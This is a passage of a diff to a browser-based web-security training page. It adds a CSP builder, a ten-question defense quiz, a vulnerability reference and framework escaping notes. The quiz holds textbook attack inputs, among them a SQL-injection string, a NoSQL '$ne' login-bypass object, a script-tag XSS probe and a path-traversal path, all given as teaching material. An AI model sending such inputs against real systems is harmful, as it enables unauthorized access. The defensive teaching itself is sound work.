+  // Parameterized query prevents SQL Injection
+  const [rows] = await pool.query('SELECT * FROM items WHERE name = ?', [searchTerm]);
+  res.json({ items: rows });
+});
 
-    function clearScannerPreferences(){
-     ignoredRules.clear();
-     ignoredLocations.clear();
-     reviewedLocations.clear();
-     saveScannerPreferences();
-     currentFindings = visibleFindings();
-     updateScanCounts();
-     renderFindings();
-     showToast('Ignored and reviewed states reset');
-    }
+app.post('/compress', (req, res) => {
+  const filename = path.basename(req.body.filename);
+  // execFile with arguments array prevents shell command injection
+  execFile('tar', ['-czf', 'output.tar.gz', filename], (error) => {
+    if (error) return res.status(500).send('Error');
+    res.send('Success');
+  });
+});`
+};
 
-    function renderFindings(){
-     const container = $('scanResults');
-     if(!currentFindings.length){
-      container.innerHTML = allFindings.length
-       ? '<div class="findcard" style="color:var(--muted);text-align:center;padding:24px">All findings are hidden by your ignore settings. Use “Reset Ignored” to show them again.</div>'
-       : '<div class="findcard" style="color:var(--muted);text-align:center;padding:24px">No security findings detected with current heuristics. Great work!</div>';
-      return;
-     }
+function loadSample(type){
+ if(SAMPLES[type]){
+  $('scanIn').value = SAMPLES[type];
+  scan();
+  showToast(`Loaded ${type} sample`);
+ }
+}
 
-     const filtered = activeFilter === 'all'
-      ? currentFindings
-      : currentFindings.filter(f => f.sev === activeFilter);
+/* ==================== ADVANCED CSP BUILDER ==================== */
+const CSP_OPTS = [
+ { id:'images', label:'Allow Images (img-src)', sub:"'self' + data: URIs + https:", def:true },
+ { id:'fonts', label:'Allow Web Fonts (font-src)', sub:"'self' + data:", def:true },
+ { id:'media', label:'Allow Media (media-src)', sub:"Audio & Video ('self')", def:false },
+ { id:'connect', label:'Allow Network Fetch (connect-src)', sub:"APIs & WebSockets ('self')", def:true },
+ { id:'inlineStyles', label:'Allow Inline Styles', sub:"Adds 'unsafe-inline' (weakens CSS security)", def:false },
+ { id:'nonceScripts', label:'Require Dynamic Nonce for Scripts', sub:"Adds 'nonce-<generated>'", def:false },
+ { id:'evalScripts', label:'Allow eval() in Scripts', sub:"Adds 'unsafe-eval' (NOT recommended)", def:false },
+ { id:'frameAncestors', label:'Prevent Clickjacking (frame-ancestors)', sub:"Restricts framing to 'none'", def:true },
+ { id:'upgrade', label:'Upgrade Insecure Requests', sub:"Forces all http:// requests to https://", def:true }
+];
 
-     if(!filtered.length){
-      container.innerHTML = `<div class="findcard" style="color:var(--muted
+function buildCspUI(){
+ $('cspOpts').innerHTML = CSP_OPTS.map(o =>
+  `<label class="cspopt">
+    <input type="checkbox" id="csp_${o.id}" ${o.def ? 'checked' : ''} onchange="buildCSP()" style="margin-top:2px">
+    <span>${o.label}<small>${o.sub}</small></span>
+   </label>`).join('');
+}
+
+function parseHostList(raw){
+ return raw.split(/[\s,]+/).map(s=>s.trim()).filter(Boolean);
+}
+
+function validReportUri(raw){
+  if(!raw) return '';
+  try{
+   const url = new URL(raw);
+   return (url.protocol === 'https:' || url.protocol === 'http:') ? url.href : '';
+  }catch(e){
+   return '';
+  }
+}
+
+function isValidCspSource(s){
+ return /^(\*|https?:\/\/[a-zA-Z0-9.\-_*]+(:\d+)?(\/[^\s]*)?|wss?:\/\/[a-zA-Z0-9.\-_*]+(:\d+)?(\/[^\s]*)?|\*\.[a-zA-Z0-9.\-_]+|'self'|'none'|'unsafe-inline'|'unsafe-eval'|'strict-dynamic'|data:|blob:)$/.test(s);
+}
+
+function applyCspPreset(type){
+ if(type === 'strict'){
+  $('csp_images').checked = true;
+  $('csp_fonts').checked = false;
+  $('csp_media').checked = false;
+  $('csp_connect').checked = true;
+  $('csp_inlineStyles').checked = false;
+  $('csp_nonceScripts').checked = true;
+  $('csp_evalScripts').checked = false;
+  $('csp_frameAncestors').checked = true;
+  $('csp_upgrade').checked = true;
+  $('cspExtra').value = '';
+  $('cspConnect').value = '';
+ } else if(type === 'spa'){
+  $('csp_images').checked = true;
+  $('csp_fonts').checked = true;
+  $('csp_media').checked = false;
+  $('csp_connect').checked = true;
+  $('csp_inlineStyles').checked = true;
+  $('csp_nonceScripts').checked = false;
+  $('csp_evalScripts').checked = false;
+  $('csp_frameAncestors').checked = true;
+  $('csp_upgrade').checked = true;
+  $('cspExtra').value = 'https://cdnjs.cloudflare.com';
+  $('cspConnect').value = 'https://api.example.com';
+ } else if(type === 'permissive'){
+  $('csp_images').checked = true;
+  $('csp_fonts').checked = true;
+  $('csp_media').checked = true;
+  $('csp_connect').checked = true;
+  $('csp_inlineStyles').checked = true;
+  $('csp_nonceScripts').checked = false;
+  $('csp_evalScripts').checked = true;
+  $('csp_frameAncestors').checked = false;
+  $('csp_upgrade').checked = true;
+  $('cspExtra').value = 'https://* *.google-analytics.com';
+  $('cspConnect').value = 'https://* wss://*';
+ }
+ buildCSP();
+ showToast(`Applied ${type} CSP preset`);
+}
+
+function buildCSP(){
+ const get = id => $('csp_'+id)?.checked;
+ const scriptExtras = parseHostList($('cspExtra').value.trim()).filter(isValidCspSource);
+ const connectExtras = parseHostList($('cspConnect').value.trim()).filter(isValidCspSource);
+
+ let d = [];
+ d.push("default-src 'self'");
+
+ let scriptSrc = "script-src 'self'";
+ if(get('nonceScripts')) scriptSrc += " 'nonce-<SERVER_NONCE>'";
+ if(get('evalScripts')) scriptSrc += " 'unsafe-eval'";
+ if(scriptExtras.length) scriptSrc += " " + scriptExtras.join(' ');
+ d.push(scriptSrc);
+
+ let styleSrc = "style-src 'self'";
+ if(get('inlineStyles')) styleSrc += " 'unsafe-inline'";
+ d.push(styleSrc);
+
+ if(get('images')) d.push("img-src 'self' data: https:");
+ if(get('fonts')) d.push("font-src 'self' data:");
+ if(get('media')) d.push("media-src 'self'");
+
+ let connectSrc = "connect-src 'self'";
+ if(connectExtras.length) connectSrc += " " + connectExtras.join(' ');
+ d.push(connectSrc);
+
+ d.push("object-src 'none'");
+ d.push("base-uri 'self'");
+ d.push("form-action 'self'");
+
+ if(get('frameAncestors')) d.push("frame-ancestors 'none'");
+ if(get('upgrade')) d.push('upgrade-insecure-requests');
+
+  const reportInput = $('cspReport').value.trim();
+  const reportTo = validReportUri(reportInput);
+ if(reportTo){
+  d.push(`report-uri ${reportTo}`);
+ }
+
+ const policyString = d.join(';\n ') + ';';
+ $('cspOut').textContent = policyString;
+
+ const singleLinePolicy = d.join('; ');
+ $('cspMetaOut').textContent = `<meta http-equiv="Content-Security-Policy" content="${singleLinePolicy}">`;
+
+ let notes = [];
+ if(get('inlineStyles')) notes.push("<b>'unsafe-inline' (style-src):</b> Weakens defense against style-based CSS keylogging or data exfiltration.");
+ if(get('evalScripts')) notes.push("<b>'unsafe-eval' (script-src):</b> Strongly discouraged! Re-enables code execution via eval() or Function constructor.");
+ if(get('nonceScripts')) notes.push("<b>Nonce Mode:</b> Ensure your server backend generates a fresh cryptographically random base64 nonce for every request and injects it into both the header and all &lt;script nonce='...'&gt; tags.");
+ if(!get('frameAncestors')) notes.push("<b>Frame Ancestors Disabled:</b> Leaves the application susceptible to UI Redressing / Clickjacking.");
+  if(reportInput && !reportTo) notes.push("<b>Reporting endpoint ignored:</b> Enter a valid absolute HTTP(S) URL.");
+
+ $('cspExplain').innerHTML = notes.length
+  ? notes.map(n => `<div style="margin-bottom:6px">${n}</div>`).join('')
+  : "<b>Policy Evaluation:</b> Excellent posture. Closes execution surfaces with default deny-all fallback.";
+}
+
+function copyCspMeta(btn){
+ const code = $('cspMetaOut').textContent;
+ const old = btn.textContent;
+ fallbackCopy(code, (ok)=>{
+  btn.textContent = ok ? '✓ Copied Meta' : 'Failed';
+  showToast(ok ? 'Meta tag copied!' : 'Copy failed');
+  setTimeout(()=> btn.textContent = old, 1400);
+ });
+}
+
+/* ==================== DEFENSE QUIZ (EXPANDED TO 10 SCENARIOS) ==================== */
+const QUIZ = [
+ {
+  q: "You are interpolating an untrusted username inside an HTML attribute: <input value=\"USER_INPUT\">. Which character set is dangerous?",
+  opts: [
+   "Only angle brackets (< and >)",
+   "Quotes (\", '), backticks (`), and equals (=)",
+   "Only semicolons (;)",
+   "Numbers and commas"
+  ],
+  correct: 1,
+  explain: "In attribute context, quotes allow breaking out of the value delimiter to inject arbitrary attributes like onfocus='alert(1)' or autofocus. Escaping quotes and backticks is critical."
+ },
+ {
+  q: "A developer uses: db.query(\"SELECT * FROM items WHERE id = \" + req.query.id). Why is quote-escaping inadequate here?",
+  opts: [
+   "Because integers do not use quotes, an attacker injects SQL commands directly without needing any quote character (e.g. 1 UNION SELECT ...)",
+   "Because MySQL does not support quotes",
+   "Because JSON parser strips quotes",
+   "It is actually completely safe"
+  ],
+  correct: 0,
+  explain: "Numeric SQL clauses are not wrapped in quotes. Escaping quotes has zero effect on numerical SQL injection. True parameter binding is the only complete fix."
+ },
+ {
+  q: "In an Express JSON API: db.users.find({ username: req.body.username }). What payload causes authentication bypass?",
+  opts: [
+   "' OR 1=1 --",
+   "{\"username\": {\"$ne\": null}} (type confusion object instead of string)",
+   "<script>alert(1)<\/script>",
+   "../../etc/passwd"
+  ],
+  correct: 1,
+  explain: "Sending a JSON object with query operator keys like $ne causes MongoDB to match any user whose username is not null, bypassing credential authentication."
+ },
+ {
+  q: "Which method eliminates command injection vulnerability when calling external programs?",
+  opts: [
+   "Escaping spaces with backslashes",
+   "Invoking the binary directly with an arguments array (execFile/spawn, shell=False) so no shell parses the string",
+   "URL-encoding all inputs",
+   "Wrapping the command in single quotes"
+  ],
+  correct: 1,
+  explain: "Bypassing the shell (/bin/sh) completely ensures that shell metacharacters (; | & $ `) are treated purely as literal argument data, preventing injection."
+ },
+ {
+  q: "Why is HTML entity escaping (e.g. &lt;script&gt;) completely ineffective when placing data inside a <script> block?",
+  opts: [
+   "Because browsers ignore entity escaping inside JavaScript script blocks and parse quotes directly",
+   "Because JavaScript only understands Base64",
+   "Because HTML escaping only works on images",
+   "Because servers automatically strip entities"
+  ],
+  correct: 0,
+  explain: "Inside <script> blocks, the browser runs the JavaScript lexer, not the HTML parser. HTML entities do not prevent string breakouts. Use JSON serialization with escaped angle brackets (\\u003c)."
+ },
+ {
+  q: "An attacker injects a Carriage Return and Line Feed (\\r\\n) into a redirect URL. What vulnerability is this?",
+  opts: [
+   "Server-Side Template Injection",
+   "HTTP Response Splitting / Header Injection",
+   "Cross-Site Request Forgery",
+   "XML External Entity"
+  ],
+  correct: 1,
+  explain: "HTTP headers are delimited by CRLF (\\r\\n). Injecting newlines allows an attacker to inject arbitrary headers like Set-Cookie or append an entire duplicate HTTP body."
+ },
+ {
+  q: "What is the primary risk of using Python's pickle.loads() on data received from an external user?",
+  opts: [
+   "Slow execution speed",
+   "Immediate Remote Code Execution (RCE) via custom __reduce__ methods during deserialization",
+   "Memory leakage only",
+   "SQL Injection"
+  ],
+  correct: 1,
+  explain: "Pickle is an executable bytecode format. Deserializing untrusted pickle byte streams enables arbitrary code execution before any validation can take place."
+ },
+ {
+  q: "Why is Math.random() considered unsafe for generating password reset tokens or session keys?",
+  opts: [
+   "It only outputs decimal numbers between 0 and 1",
+   "It uses a non-cryptographic PRNG whose internal state can be computed from previously observed outputs",
+   "It is too slow in browsers",
+   "It conflicts with HTTPS"
+  ],
+  correct: 1,
+  explain: "Standard PRNG algorithms (like xorshift) are designed for speed, not cryptographic unpredictability. Use crypto.getRandomValues() or crypto.randomBytes()."
+ },
+ {
+  q: "What does the Content-Security-Policy directive 'frame-ancestors 'none'' protect against?",
+  opts: [
+   "Clickjacking / UI Redressing attacks",
+   "Cross-Site Scripting only",
+   "SQL Injection",
+   "Password brute forcing"
+  ],
+  correct: 0,
+  explain: "frame-ancestors 'none' instructs the browser never to allow the webpage to be embedded inside an <iframe> or <frame>, completely preventing Clickjacking."
+ },
+ {
+  q: "When preventing Path Traversal (e.g. ../../../../etc/passwd), what is the definitive check?",
+  opts: [
+   "Stripping the string '../'",
+   "Resolving the absolute path and verifying it starts with the canonical root directory",
+   "Converting the filename to lowercase",
+   "Checking that the file ends in .jpg"
+  ],
+  correct: 1,
+  explain: "Simple string replacements can be bypassed using recursive sequences (....//). Resolving the canonical path and checking that it begins with the allowed base path is the foolproof defense."
+ }
+];
+
+let quizIdx = 0, quizScore = 0, quizAnswered = false;
+
+function renderQuiz(){
+ const card = $('quizCard');
+ if(quizIdx >= QUIZ.length){
+  const pct = Math.round((quizScore / QUIZ.length) * 100);
+  card.innerHTML = `
+   <div style="text-align:center;padding:20px 10px">
+    <h2>Challenge Complete!</h2>
+    <div style="font-size:36px;font-family:'Fraunces';font-weight:700;color:var(--safe);margin:12px 0">
+     ${quizScore} / ${QUIZ.length} (${pct}%)
+    </div>
+    <p class="sub" style="font-size:14px;max-width:50ch;margin:0 auto 20px">
+     ${quizScore === QUIZ.length
+      ? 'Outstanding! You demonstrated an expert grasp of defensive security principles across all contexts.'
+      : quizScore >= 7
+      ? 'Great job! You have a solid grasp of core sanitization patterns. Review the missed questions in the reference tab.'
+      : 'Good effort! Review the Context Playground and Vulnerability Reference tabs to deepen your defensive fundamentals.'}
+    </p>
+    <button class="action-btn" style="padding:8px 16px;font-size:13px" onclick="restartQuiz()">↻ Retake Quiz</button>
+   </div>`;
+  return;
+ }
+
+ const item = QUIZ[quizIdx];
+ quizAnswered = false;
+ const progressPct = Math.round(((quizIdx) / QUIZ.length) * 100);
+
+ card.innerHTML = `
+  <div style="display:flex;justify-content:space-between;align-items:center">
+   <span style="font-size:12px;color:var(--muted);font-weight:600">Question ${quizIdx + 1} of ${QUIZ.length}</span>
+   <span class="badge" style="background:var(--safe-bg);color:var(--safe)">Score: ${quizScore}</span>
+  </div>
+
+  <div class="quiz-progress">
+   <div class="quiz-progress-fill" style="width:${progressPct}%"></div>
+  </div>
+
+  <h2 style="margin-top:6px;font-size:17px;line-height:1.4">${escapeHtml(item.q)}</h2>
+  <div id="quizOpts" style="margin-top:14px;display:grid;gap:8px"></div>
+  <div id="quizFeedback" class="explain" style="display:none;margin-top:12px"></div>
+  <button id="quizNext" class="action-btn" style="margin-top:14px;display:none;padding:8px 16px" onclick="nextQuiz()">Next Question →</button>
+ `;
+
+ const opts = $('quizOpts');
+ item.opts.forEach((o, i) => {
+  const b = document.createElement('button');
+  b.className = 'quizopt';
+  b.textContent = o;
+  b.onclick = () => answerQuiz(i);
+  opts.appendChild(b);
+ });
+}
+
+function answerQuiz(i){
+ if(quizAnswered) return;
+ quizAnswered = true;
+ const item = QUIZ[quizIdx];
+ const opts = $('quizOpts').children;
+
+ for(let j = 0; j < opts.length; j++){
+  opts[j].disabled = true;
+  if(j === item.correct){
+   opts[j].style.background = 'var(--safe-bg)';
+   opts[j].style.borderColor = 'var(--safe)';
+   opts[j].style.color = 'var(--safe)';
+   opts[j].style.fontWeight = '600';
+  } else if(j === i){
+   opts[j].style.background = 'var(--danger-bg)';
+   opts[j].style.borderColor = 'var(--danger)';
+   opts[j].style.color = 'var(--danger)';
+  }
+ }
+
+ if(i === item.correct) quizScore++;
+
+ const fb = $('quizFeedback');
+ fb.style.display = 'block';
+ fb.innerHTML = `<b>${i === item.correct ? '✓ Correct.' : '✗ Incorrect.'}</b> ${item.explain}`;
+ $('quizNext').style.display = 'inline-block';
+}
+
+function nextQuiz(){ quizIdx++; renderQuiz(); }
+function restartQuiz(){ quizIdx = 0; quizScore = 0; renderQuiz(); }
+
+/* ==================== VULNERABILITY REFERENCE ==================== */
+const REF = [
+ ['Cross-Site Scripting (XSS)', 'Context-aware output escaping / DOMPurify', 'Untrusted text is inserted into DOM sinks without context encoding. Defense depends on destination: HTML body (&lt; &gt;), attributes (quotes), JS blocks (JSON serialization), or URLs (percent encoding).'],
+ ['SQL Injection (SQLi)', 'Parameterized queries / Prepared statements', 'Untrusted values alter database query structure. Parameterization isolates code syntax from variable data at the database protocol driver level.'],
+ ['NoSQL Injection', 'Type coercion & strict schema validation', 'JSON requests allow object inputs containing operator keys ($ne, $gt). Coerce expected primitive types (String(input)) and validate against a strict JSON schema.'],
+ ['Command Injection', 'Bypass the shell (execFile / array args)', 'Passing strings to shell interpreters allows metacharacters (; | & `) to execute additional commands. Use direct process execution APIs with argument arrays.'],
+ ['Path Traversal', 'Canonical path resolution & containment check', 'Sequences like ../ navigate outside storage bounds. Strip non-alphanumeric chars, resolve canonical path with path.resolve(), and verify startsWith(baseDir).'],
+ ['HTTP Response Splitting', 'Strip CR (\\r) and LF (\\n) characters', 'Line breaks in headers allow injecting forged Set-Cookie or location headers. Strip all carriage returns and line feeds before writing to response headers.'],
+ ['Log Forging / Injection', 'Escape or sanitize line breaks in log strings', 'Newlines in logged text can forge counterfeit log entries to mislead forensic investigations. Replace \\r and \\n with literal escaped tokens.'],
+ ['Server-Side Request Forgery (SSRF)', 'Enforce strict host allowlists & block internal IPs', 'User-supplied URLs can probe internal networks (127.0.0.1, 169.254.169.254). Check DNS resolutions and reject loopback, link-local, and private subnets.'],
+ ['Open Redirect', 'Strict local path or domain allowlists', 'Redirecting to unvalidated external URLs assists phishing campaigns. Only redirect to relative paths beginning with a single / or check against an approved domain list.'],
+ ['Regex Denial of Service (ReDoS)', 'Avoid nested quantifiers & enforce input length', 'Overlapping repeated expressions cause exponential computational backtracking on crafted strings. Flatten patterns and enforce maximum input length before matching.'],
+ ['Insecure Deserialization', 'Use safe formats (JSON) over native object graphs', 'Deserializing native binary graphs (pickle, unserialize, ObjectInputStream) invokes magic constructor gadgets. Use plain data formats like JSON.'],
+ ['Broken CORS & CSRF', 'Validate origin explicitly & enforce SameSite cookies', 'Wildcard CORS headers combined with credentials allow third-party data theft. Echo back explicit allowlisted origins and use SameSite=Lax/Strict session cookies.']
+];
+
+function buildRef(){
+ $('refgrid').innerHTML = REF.map(([t,p,d]) =>
+  `<div class="refcard"><h3>${t}</h3><div class="principle">${p}</div><p>${d}</p></div>`).join('');
+}
+
+const FRAMEWORKS = [
+ ['React', 'Auto-escapes JSX text nodes', '{userInput} inside JSX renders as text, neutralizing XSS. Danger arises when using dangerouslySetInnerHTML, which must be paired with DOMPurify.'],
+ ['Vue.js', 'Auto-escapes {{ }} mustache bindings', 'Vue escapes template interpolations by default. Avoid v-html with untrusted data; only use it for sanitized rich text.'],
+ ['Angular', 'Built-in DOM Sanitizer', 'Angular automatically inspects and sanitizes bound HTML, styles, and URLs. bypassSecurityTrustHtml intentionally disables this protection.'],
+ ['Django (Python)', 'Auto-escapes template variables', 'Django templates escape variable outputs automatically. The |safe filter and {% autoescape off %} block explicitly opt out of protection.'],
+ ['Ruby on Rails', 'ERB auto-escaping', 'Modern Rails automatically HTML-escapes <%= %> output. Bypasses like raw(), .html_safe, and <%== %> should be subjected to mandatory security review.'],
+ ['Laravel / Blade (PHP)', 'Double braces {{ }} escape HTML', 'Blade template {{ $user }} escapes output via htmlspecialchars. The unescaped syntax {!! $user !!} should be avoided for user input.']
+];
+
+function buildFrameworks(){
+ $('frameworkgrid').innerHTML = FRAMEWORKS.map(([t,p,d]) =>
+  `<div class="refcard"><h3>${t}</h3><div class="principle">${p}</div><p>${d}</p></div>`).join('');
+}
+
+/* ==================== INITIALIZATION ==================== */
+buildNav();
+renderPayloadButtons();
+$('raw').value = CTX[currentCtx].placeholder;
+render();
+buildRef();
+buildFrameworks();
+buildCspUI();
+buildCSP();
+ loadScannerState();
+ initFileDrop();
+ renderHistory();
+renderQuiz();
+</script>
+</body>
+</html>
